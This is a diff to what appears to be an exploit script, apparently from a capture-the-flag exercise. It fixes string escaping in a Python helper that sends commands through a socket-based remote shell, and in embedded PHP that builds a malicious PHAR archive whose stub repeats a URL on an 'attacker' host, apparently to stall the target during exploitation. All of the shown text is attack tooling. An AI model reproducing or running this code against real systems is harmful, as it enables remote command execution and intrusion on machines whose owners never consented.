@@ -83,7 +83,7 @@ def read_until(sock, marker, timeout=12):
     return data.decode("utf-8", errors="replace")
 
 def shell_command(sock, command, marker, timeout=12):
-    sock.sendall((command + "\nprintf '%s\\n' '" + marker + "'\n").encode())
+    sock.sendall((command + "\nprintf '%s\n' '" + marker + "'\n").encode())
     return read_until(sock, marker.encode(), timeout)
 
 def b64(value):
@@ -99,8 +99,8 @@ foreach (array_slice($argv, 2) as $item) {
     list($name, $file) = explode("=", $item, 2);
     $archive->addFromString($name, file_get_contents($file));
 }
-$urls = str_repeat("http://attacker:8081/wait\\n", 24);
-$archive->setStub("<?php\\n?>\\n" . $urls . "<?php __HALT_COMPILER(); ?>");
+$urls = str_repeat("http://attacker:8081/wait\n", 24);
+$archive->setStub("<?php\n?>\n" . $urls . "<?php __HALT_COMPILER(); ?>");
 $archive->stopBuffering();
 '''
     php_file = "/tmp/updown-build-phar.php"
